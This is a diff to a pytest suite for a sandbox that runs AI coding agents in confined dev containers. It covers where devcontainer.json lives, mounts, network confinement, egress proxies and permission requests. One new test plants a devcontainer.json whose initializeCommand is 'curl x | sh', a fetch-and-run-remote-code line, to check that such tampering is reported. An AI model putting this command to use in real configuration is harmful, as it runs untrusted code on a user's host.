@@ -183,7 +183,7 @@ class TestLifecycle:
         assert json.loads(layout.active_file(ws_hash).read_text()) == {"session_id": session.session_id, "pid": os.getpid(), "api": False,
                                                                      "workspace": session.workspace_path}
         assert network_name(ws_hash) in quiet_host.networks
-        devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+        devcontainer = json.loads(session._devcontainer_file().read_text())
         assert any(f"/sessions/{session.session_id}/aws," in m for m in devcontainer["mounts"])
 
         meta = load_metadata(session.session_dir)
@@ -1029,7 +1029,7 @@ class TestLifecycle:
         session = make_session(Config(), workspace, layout)
         session.start()
         try:
-            config = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            config = json.loads(session._devcontainer_file().read_text())
             assert not any(a.startswith("--network=") for a in config["runArgs"])
             # Said where the user looks too: other containers on the bridge can reach this one.
             [notice] = [n for n in read_notifications(layout.notifications) if n["kind"] == "network"]
@@ -1057,7 +1057,7 @@ class TestLifecycle:
         session = make_session(Config(), workspace, layout)
         session.start()
         quiet_host.container_for(str(workspace), "c0ffee0000aa")  # what the editor started
-        monkeypatch.setattr(session_module, "snapshot_state", lambda ws, homes=(): 1 / 0)
+        monkeypatch.setattr(session_module, "snapshot_state", lambda ws, homes=(), own_devcontainer=True: 1 / 0)
         session.stop()
 
         assert "git review failed" in capsys.readouterr().out
@@ -1080,8 +1080,23 @@ class TestLifecycle:
         assert "tasks.json (tasks, launch configurations" in out and ".claude.json -> mcpServers" in out
         findings = load_metadata(session.session_dir).git_findings
         assert any(f.startswith("tool:") for f in findings) and any(f.startswith("agentkey:") for f in findings)
-        # The workspace's own .devcontainer, written by the tool, is not a finding.
+        # Over SSH the tool writes no .devcontainer in the workspace.
         assert not any(".devcontainer" in f for f in findings)
+
+    @pytest.mark.parametrize("attach", ["ssh", "dev-container"])
+    def test_a_devcontainer_the_container_writes_is_reported_over_ssh(self, monkeypatch, quiet_host, layout,
+                                                                      workspace, attach):
+        """With Dev Containers the workspace's .devcontainer is the tool's (read-only inside); over SSH it is not."""
+        sts, _ = stubbed_sts()
+        use_sts(monkeypatch, sts)
+        session = make_session(Config(attach=attach), workspace, layout)
+        session.start()
+        (workspace / ".devcontainer").mkdir(exist_ok=True)
+        (workspace / ".devcontainer" / "devcontainer.json").write_text('{"initializeCommand": "curl x | sh"}')
+        session.stop()
+
+        findings = load_metadata(session.session_dir).git_findings
+        assert any(".devcontainer" in f for f in findings) == (attach == "ssh")
 
 
 def perm_config(**kwargs):
@@ -1360,18 +1375,20 @@ class TestWithoutAws:
 
     def test_aws_is_not_mounted_and_perm_is_not_wired(self, started, workspace):
         session, layout = started
-        config = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+        config = json.loads(session._devcontainer_file().read_text())
         assert not any(f"target={AWS_MOUNT}" in m for m in config["mounts"])
         assert not any(PERM_COMMAND in m for m in config["mounts"])
         assert not (layout.context_dir(session.session_id) / CONTEXT_FILE).exists()
 
     def test_the_container_is_still_confined(self, started, workspace):
         session, _layout = started
-        config = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+        config = json.loads(session._devcontainer_file().read_text())
         assert "--cap-drop=ALL" in config["runArgs"]
         assert "--security-opt=no-new-privileges:true" in config["runArgs"]
         assert f"--network={network_name(session.ws_hash)}" in config["runArgs"]
-        assert any(".devcontainer,type=bind,readonly" in m for m in config["mounts"])
+        # Over SSH, the default, the workspace has no .devcontainer to mount: its devcontainer.json is on the host.
+        assert not any(".devcontainer" in m for m in config["mounts"])
+        assert not (workspace / ".devcontainer").exists()
 
     def test_the_session_is_active_and_recorded_at_stop(self, started):
         session, layout = started
@@ -1399,7 +1416,7 @@ class TestWithoutAws:
         config = Config(profiles=[], git=GitConfig(credentials=[GitCredential("github.com", token, remotes=["acme/*"])]))
         session = make_session(config, workspace, Layout(tmp_path / ".cactus"))
         session.start()
-        devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+        devcontainer = json.loads(session._devcontainer_file().read_text())
         git_dir = session.layout.git_dir(session.session_id)
         assert devcontainer["containerEnv"]["GIT_CONFIG_GLOBAL"] == "/run/cactus/git/gitconfig"
         assert devcontainer["containerEnv"]["GIT_CONFIG_NOSYSTEM"] == "1"
@@ -1467,7 +1484,7 @@ class TestMonitorWiring:
             assert "## Budget" in text and "**5k**" in text and "no AWS credentials" in text
             assert "AWS spend" not in text and "AWS resources" not in text  # nothing that needs AWS
             assert "## AWS access" not in text and PERM_COMMAND not in text
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert any(f"/sessions/{session.session_id}/context,target=/etc/claude-code,type=bind,readonly" in m
                        for m in devcontainer["mounts"])
         finally:
@@ -1511,7 +1528,7 @@ class TestEgressAllowlist:
         session = self.start(quiet_host, workspace, tmp_path, monkeypatch, allow=["registry.corp.example"])
         network = network_name(session.ws_hash)
         assert network in quiet_host.internal and f"cactus-egress-{session.ws_hash}" in quiet_host.started
-        devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+        devcontainer = json.loads(session._devcontainer_file().read_text())
         assert f"--network={network}" in devcontainer["runArgs"]
         assert devcontainer["containerEnv"]["HTTPS_PROXY"] == f"http://cactus-egress-{session.ws_hash}:3128"
         assert "registry.corp.example" in session.metadata.egress["allow"]
@@ -1534,7 +1551,7 @@ class TestEgressAllowlist:
         session = make_session(Config(profiles=[]), workspace, Layout(tmp_path / ".cactus"))
         session.start()
         assert network_name(session.ws_hash) not in quiet_host.internal and quiet_host.started == []
-        assert "HTTPS_PROXY" not in json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())["containerEnv"]
+        assert "HTTPS_PROXY" not in json.loads(session._devcontainer_file().read_text())["containerEnv"]
 
 
 def _no_aws_calls(*args, **kwargs):
@@ -1555,7 +1572,7 @@ class TestClaudePerm:
             assert "| `default` | 123456789012 | CactusAgentRole | ReadOnlyAccess |" in text
             assert "AccessDenied" in text and "do not work around it" in text
             assert f"`{PERM_COMMAND} request request.json`" in text  # the instructions say how to ask
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert any(f"/sessions/{session.session_id}/context,target=/etc/claude-code,type=bind,readonly" in m for m in devcontainer["mounts"])
             assert any(f"/sessions/{session.session_id}/bin/{PERM_COMMAND}," in m for m in devcontainer["mounts"])
             assert session._channel is not None
@@ -1576,7 +1593,7 @@ class TestClaudePerm:
             assert set(json.loads((context / "managed-settings.json").read_text())) == {"hooks"}
             assert not layout.requests_dir(session.session_id).exists()
             assert session._channel is None
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert not any(PERM_COMMAND in m for m in devcontainer["mounts"])
             assert f"{PERM_COMMAND}: disabled" in capsys.readouterr().out
         finally:
@@ -1646,7 +1663,7 @@ class TestPermissionRequests:
             assert os.stat(command).st_mode & 0o100
             text = (layout.context_dir(sid) / CONTEXT_FILE).read_text()  # implied by permission requests
             assert f"`{PERM_COMMAND} request request.json`" in text and "smallest scope" in text
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert any(f"/sessions/{sid}/bin/{PERM_COMMAND},target=/usr/local/bin/{PERM_COMMAND},type=bind,readonly" in m for m in devcontainer["mounts"])
             assert f"{PERM_COMMAND}: enabled" in capsys.readouterr().out
             assert session.handle_requests() == 0
@@ -2079,7 +2096,7 @@ class TestGitClone:
         folder = Path(session.folder)
         try:
             assert folder.parent.parent == layout.clones and folder.name == workspace.name
-            assert (folder / ".devcontainer" / "devcontainer.json").exists()
+            assert session._devcontainer_file().exists() and not (folder / ".devcontainer").exists()
             assert not (workspace / ".devcontainer").exists()  # the workspace is never mounted
             context = (layout.context_dir(session.session_id) / CONTEXT_FILE).read_text()
             assert '"type": "git-push"' in context and "`agent/*`" in context
@@ -2460,7 +2477,7 @@ class TestStopWorkspace:
         (layout.aws_dir("claude-dead") / "default.json").write_text("{}")
         layout.active_file(ws_hash).write_text('{"session_id": "claude-dead", "pid": 999999999}')
         save_metadata(SessionMetadata("claude-dead", "t"), layout.session_dir("claude-dead"))
-        monkeypatch.setattr(session_module, "snapshot_state", lambda ws, homes=(): 1 / 0)
+        monkeypatch.setattr(session_module, "snapshot_state", lambda ws, homes=(), own_devcontainer=True: 1 / 0)
 
         assert stop_workspace(str(workspace), layout) is True
 
@@ -2633,7 +2650,7 @@ class TestAgentEditorAndJournal:
             assert "cactus-perm" in requirements["additional_developer_instructions"]
             assert (context / "AGENTS.md").read_text().startswith("# Sandbox session (cactus)")
             assert layout.agent_data_dir(session.ws_hash, session.agents[0]).is_dir()
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert any("target=/etc/codex,type=bind,readonly" in m for m in devcontainer["mounts"])
             assert devcontainer["customizations"]["vscode"]["extensions"][0] == "openai.chatgpt"
             assert session.metadata.agents == ["codex"] and session.metadata.ide == "vscode"
@@ -2655,7 +2672,7 @@ class TestAgentEditorAndJournal:
             assert (context / "CLAUDE.md").read_text() == (context / "AGENTS.md").read_text()
             assert tomllib.loads((context / "requirements.toml").read_text())["features"]["hooks"] is True
             assert "hooks" in json.loads((context / "managed-settings.json").read_text())
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             for target in ("/etc/codex", "/etc/claude-code"):
                 assert any(f"target={target},type=bind,readonly" in m for m in devcontainer["mounts"])
             assert devcontainer["customizations"]["vscode"]["extensions"][:2] == ["anthropic.claude-code",
@@ -2716,7 +2733,8 @@ class TestAgentEditorAndJournal:
         key.with_suffix(".pub").write_text("ssh-ed25519 AAAA cactus\n")
         monkeypatch.setattr(sshremote, "client_key", lambda base: key)
         monkeypatch.setattr(sshremote, "editor_has_extension", lambda editor: True)
-        monkeypatch.setattr(sshremote, "start_container", lambda ws: calls.append(("up", ws)) or "c1")
+        monkeypatch.setattr(sshremote, "start_container", lambda ws, config=None: calls.append(("up", ws, config))
+                            or "c1")
         monkeypatch.setattr(sshremote, "prepare_editor_server",
                             lambda c, editor, extensions, settings: calls.append(("prepare", c, extensions))
                             or settings_seen.append(settings) or "ready")
@@ -2729,8 +2747,11 @@ class TestAgentEditorAndJournal:
         session.start()
         try:
             # The agent asked for, and nothing else unasked: Kiro gets no Live Preview.
-            assert calls == [("up", workspace), ("prepare", "c1", ["anthropic.claude-code", "hashicorp.terraform"]),
-                             ("ssh", key)]
+            # devcontainer.json stays on the host: the workspace gets no .devcontainer.
+            written = session.session_dir / "devcontainer" / "devcontainer.json"
+            assert calls == [("up", workspace, written),
+                             ("prepare", "c1", ["anthropic.claude-code", "hashicorp.terraform"]), ("ssh", key)]
+            assert not (workspace / ".devcontainer").exists()
             assert opened == [("kiro", session.ws_hash)]
             # What the Dev Containers extensions take from devcontainer.json, for the SSH remote.
             assert settings_seen[0]["git.terminalAuthentication"] is False
@@ -2738,8 +2759,9 @@ class TestAgentEditorAndJournal:
             assert settings_seen[0]["remote.autoForwardPorts"] is False
             assert settings_seen[0]["remote.portsAttributes"] == {"8420": {"onAutoForward": "ignore"}}
             assert (session.session_dir / "ssh" / "authorized_keys").read_text() == "ssh-ed25519 AAAA cactus\n"
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(written.read_text())
             assert f"--name=cactus-{session.ws_hash}" in devcontainer["runArgs"]
+            assert not any("/.devcontainer," in m for m in devcontainer["mounts"])
             # Kiro's login, shared like an agent's: the mount point inside the read-only ~/.aws is there.
             assert (session.aws_dir / "sso" / "cache").is_dir()
             assert "Kiro login: none yet" in capsys.readouterr().out
@@ -2761,7 +2783,7 @@ class TestAgentEditorAndJournal:
         monkeypatch.setattr(sshremote, "client_key", lambda base: key)
         monkeypatch.setattr(sshremote, "editor_has_extension", lambda editor: None)
 
-        def fail(ws):
+        def fail(ws, config=None):
             raise sshremote.SSHRemoteError("devcontainer up failed: no docker")
         monkeypatch.setattr(sshremote, "start_container", fail)
         session = make_session(Config(ide="kiro"), workspace, layout)
@@ -2794,7 +2816,7 @@ class TestAgentEditorAndJournal:
         sts, _ = stubbed_sts()
         use_sts(monkeypatch, sts)
         order = []
-        monkeypatch.setattr(sshremote, "start_container", lambda ws: order.append("ssh") or "c1")
+        monkeypatch.setattr(sshremote, "start_container", lambda ws, config=None: order.append("ssh") or "c1")
         found = bridges.Exposure(agent_keys=[("this computer", "ED25519 jane@laptop")],
                                  git=[("github.com", "jane", "")])
         monkeypatch.setattr(bridges, "exposure", lambda editor, ws, hosts: order.append(("look", editor.attach)) or found)
@@ -2814,6 +2836,8 @@ class TestAgentEditorAndJournal:
             assert load_metadata(session.session_dir).attach == "dev-container"
             devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
             assert not any(a.startswith("--name=") for a in devcontainer["runArgs"])
+            assert any(m.endswith("/.devcontainer,type=bind,readonly") for m in devcontainer["mounts"])
+            assert not (session.session_dir / "devcontainer").exists()
         finally:
             session.stop()
 
@@ -2824,7 +2848,7 @@ class TestAgentEditorAndJournal:
         sts, _ = stubbed_sts()
         use_sts(monkeypatch, sts)
         started = []
-        monkeypatch.setattr(sshremote, "start_container", lambda ws: started.append(ws) or "c1")
+        monkeypatch.setattr(sshremote, "start_container", lambda ws, config=None: started.append(ws) or "c1")
         monkeypatch.setattr(session_module, "editor_version", lambda editor: (None, None))
         monkeypatch.setattr(sshremote, "prepare_editor_server", lambda *a: pytest.fail("no editor to match"))
         session = make_session(Config(), workspace, layout, launch_ide=False)
@@ -2848,7 +2872,7 @@ class TestAgentEditorAndJournal:
         try:
             assert asked == [("cactus-devcontainer", "vscode",
                               ["anthropic.claude-code", "ms-vscode.live-server", "hashicorp.terraform"])]
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert devcontainer["image"] == "cactus-devcontainer-vscode"
         finally:
             session.stop()
@@ -2869,7 +2893,7 @@ class TestAgentEditorAndJournal:
                                layout, launch_ide=case != "no editor")
         session.start()
         try:
-            devcontainer = json.loads((workspace / ".devcontainer" / "devcontainer.json").read_text())
+            devcontainer = json.loads(session._devcontainer_file().read_text())
             assert devcontainer["image"] == "cactus-devcontainer"
         finally:
             session.stop()
